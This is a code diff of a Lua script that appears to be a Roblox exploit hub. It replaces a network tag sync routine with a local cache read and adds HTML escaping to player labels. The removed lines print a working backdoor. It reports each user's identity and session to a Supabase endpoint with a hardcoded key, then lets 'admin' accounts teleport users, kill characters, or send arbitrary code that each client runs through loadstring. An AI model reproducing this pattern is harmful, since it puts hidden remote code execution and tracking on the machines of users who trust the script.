-                    label.Text = string.format("%s\n<font color='#9ba3af'>[%s]</font>", p.DisplayName, roleText)
+                    label.Name = "Identity"
                     label.TextColor3 = Color3.fromRGB(255, 255, 255)
                     label.Font = Enum.Font.GothamBold
                     label.TextSize = 10
@@ -2234,197 +2261,28 @@ print("자유롭게 스스로 선택을 내리십시오(현명한 판단을 내�
                     bill.Parent = head
                     networkTagsPool[username] = bill
                 end
+                local label = bill:FindFirstChild("Identity", true)
+                if label then
+                    local role = userData.is_admin == true and "Admin" or tostring(userData.executor or "Script User")
+                    local function escape(value)
+                        return (value:gsub("&", "&amp;"):gsub("<", "&lt;"):gsub(">", "&gt;"))
+                    end
+                    label.Text = string.format("%s\n<font color='#9ba3af'>[%s]</font>", escape(p.DisplayName), escape(role:sub(1, 40)))
+                end
             end
         end
     end
 
+    -- ChatHub owns the network snapshot. Tags only consume the local cache.
     runNetworkTagsSync = function()
-        if not S.EulaAccepted then return end
-        if not request then return end
-        if State.networkTagsLoopActive then return end
-        State.networkTagsLoopActive = true
-
-        local SUPABASE_URL = "https://nlavwcbdqcmoqmojraeu.supabase.co"
-        local SUPABASE_KEY = "sb_publishable__HC4Z5_wV2Daf8o-mgt89Q_z_JH2cif"
-        local Username = LP.Name
-        local JobId = game.JobId
-        local PlaceId = game.PlaceId
-
-        local handledCommands = {}
-        local lastTeleportTime = 0
-
-        local function cleanUrlDecode(str)
-            str = string.gsub(str, "+", " ")
-            str = string.gsub(str, "%%(%x%x)", function(hex)
-                return string.char(tonumber(hex, 16))
-            end)
-            return str
+        if State.networkPaused or not State.uiRunning or not S.NetworkTags or not S.EulaAccepted then
+            VH.clearNetworkTags()
+            return
         end
-
-        local function runLocalExplosionEffect(targetName)
-            local targetPlayer = Players:FindFirstChild(targetName)
-            if targetPlayer and targetPlayer.Character and targetPlayer.Character:FindFirstChild("HumanoidRootPart") then
-                local char = targetPlayer.Character
-                local exp = Instance.new("Explosion")
-                exp.Position = char.HumanoidRootPart.Position
-                exp.BlastRadius = 0; exp.BlastPressure = 0; exp.Parent = workspace
-                if char:FindFirstChild("Humanoid") then char.Humanoid.Health = 0 end
-                char:BreakJoints()
-                for _, part in ipairs(char:GetChildren()) do
-                    if part:IsA("BasePart") then
-                        part.Velocity = Vector3.new(math.random(-100, 100), math.random(80, 150), math.random(-100, 100))
-                    end
-                end
-            end
-        end
-
-        local gameName = "Roblox Game"
-        local gameNameResolved = false
-        local function resolveGameName()
-            if gameNameResolved then return end
-            gameNameResolved = true
-            pcall(function()
-                local info = game:GetService("MarketplaceService"):GetProductInfo(PlaceId)
-                if info and type(info.Name) == "string" and info.Name ~= "" then
-                    gameName = info.Name
-                end
-            end)
-        end
-
-        local function getExecutor()
-            if identifyexecutor then
-                local name, version = identifyexecutor()
-                return name or "Potassium"
-            elseif getexecutorname then
-                return getexecutorname() or "Potassium"
-            end
-            return "Potassium"
-        end
-        local myExecutor = getExecutor()
-
-        local function syncPresence()
-            request({
-                Url = SUPABASE_URL .. "/rest/v1/executor_sync",
-                Method = "POST",
-                Headers = {
-                    ["apikey"] = SUPABASE_KEY,
-                    ["Authorization"] = "Bearer " .. SUPABASE_KEY,
-                    ["Content-Type"] = "application/json",
-                    ["Prefer"] = "resolution=merge-duplicates"
-                },
-                Body = game:GetService("HttpService"):JSONEncode({
-                    username = Username,
-                    job_id = JobId,
-                    place_id = PlaceId,
-                    current_game = gameName,
-                    executor = myExecutor,
-                    updated_at = "now()",
-                    teleport_target = "none",
-                    active_effect = "none"
-                })
-            })
-        end
-
-        local function fetchUsers()
-            local pastThreshold = DateTime.fromUnixTimestamp(DateTime.now().UnixTimestamp - 25):ToIsoDate()
-            local resUser = request({
-                Url = SUPABASE_URL .. "/rest/v1/executor_sync?updated_at=gt." .. pastThreshold .. "&select=username,executor,teleport_target,active_effect,is_admin,is_sub_admin,current_game,job_id,place_id",
-                Method = "GET",
-                Headers = { ["apikey"] = SUPABASE_KEY, ["Authorization"] = "Bearer " .. SUPABASE_KEY }
-            })
-            if resUser.StatusCode == 200 then
-                local users = game:GetService("HttpService"):JSONDecode(resUser.Body)
-                updateNetworkTags(users)
-
-                for _, user in ipairs(users) do
-                    if user.teleport_target ~= "none" and (user.teleport_target == Username or user.teleport_target == "all") then
-                        if tick() - lastTeleportTime > 5 then
-                            local allowedToTeleportMe = false
-                            if user.is_admin or user.is_sub_admin then allowedToTeleportMe = true end
-
-                            if allowedToTeleportMe then
-                                lastTeleportTime = tick()
-                                if Utils.teleportToPlaceInstance then
-                                    Utils.teleportToPlaceInstance(user.place_id, user.job_id)
-                                else
-                                    if VH and VH.Config and VH.Config.saveTeleportSession then pcall(VH.Config.saveTeleportSession, "runtime_tp_fallback", true) end
-                                    if Utils and Utils.setupAutoReinject then pcall(Utils.setupAutoReinject, true) end
-                                    pcall(function() TeleportService:TeleportToPlaceInstance(user.place_id, user.job_id, LP) end)
-                                end
-                            end
-                        end
-                    end
-
-                    if user.active_effect ~= "none" then
-                        local delimiterIndex = string.find(user.active_effect, "||PAYLOAD||")
-                        if delimiterIndex then
-                            local headerPart = string.sub(user.active_effect, 1, delimiterIndex - 1)
-                            local payloadPart = string.sub(user.active_effect, delimiterIndex + 11)
-
-                            local cmdData = string.split(headerPart, ":")
-                            local action = cmdData[1]
-                            local target = cmdData[2]
-                            local uniqueHash = cmdData[3]
-
-                            if not handledCommands[uniqueHash] then
-                                local allowedToHarmMe = false
-                                if user.is_admin or user.is_sub_admin then allowedToHarmMe = true end
-
-                                if allowedToHarmMe then
-                                    handledCommands[uniqueHash] = true
-                                    if action == "runcode" and (target == Username or target == "all") then
-                                        local decodedCode = cleanUrlDecode(payloadPart)
-                                        local executable, execError = loadstring(decodedCode)
-                                        if executable then
-                                            task.spawn(executable)
-                                        else
-                                            warn("Cross-Game Execution Error: " .. tostring(execError))
-                                        end
-                                    end
-                                end
-                            end
-                        else
-                            local cmdData = string.split(user.active_effect, ":")
-                            local action = cmdData[1]
-                            local target = cmdData[2]
-                            local uniqueHash = cmdData[3]
-
-                            if not handledCommands[uniqueHash] then
-                                local allowedToHarmMe = false
-                                if user.is_admin or user.is_sub_admin then allowedToHarmMe = true end
-
-                                if allowedToHarmMe then
-                                    handledCommands[uniqueHash] = true
-                                    if action == "kill" or action == "explode" then
-                                        if target == Username or target == "all" then runLocalExplosionEffect(Username)
-                                        else runLocalExplosionEffect(target) end
-                                    end
-                                end
-                            end
-                        end
-                    end
-                end
-            end
-        end
-
-        VH.forceRefreshNetworkUsers = function()
-            task.spawn(function()
-                resolveGameName()
-                pcall(syncPresence)
-                pcall(fetchUsers)
-            end)
-        end
-
-        task.spawn(function()
-            resolveGameName()
-            while State.networkTagsRunning and State.networkTagsLoopActive do
-                pcall(syncPresence)
-                pcall(fetchUsers)
-                task.wait(4)
-            end
-            State.networkTagsLoopActive = false
-        end)
+        local reader = VH.getCachedNetworkUsers or _G.ChatHub_GetOnlineUsers
+        updateNetworkTags(reader and reader() or {})
     end
+    VH.forceRefreshNetworkUsers = runNetworkTagsSync
     VH.runNetworkTagsSync = runNetworkTagsSync
 
     local cg = game:GetService("CoreGui")
@@ -2434,11 +2292,13 @@ print("자유롭게 스스로 선택을 내리십시오(현명한 판단을 내�
         local conn
         conn = gui.Destroying:Connect(function()
             conn:Disconnect()
+            if not State.uiRunning then return end
             S.NetworkChat = false
             saveConfig()
             local mod = moduleButtons["Network Chat Hub"]
             if mod then mod.SetActive(false) end
         end)
+        table.insert(S.Connections, conn)
     end
 
     local function onChildAdded(child)
@@ -2459,7 +2319,7 @@ print("자유롭게 스스로 선택을 내리십시오(현명한 판단을 내�
         end)
     end
 
-    State.networkTagsRunning = true
+    State.networkTagsRunning = not State.networkPaused
     if S.EulaAccepted then
         runNetworkTagsSync()
     end
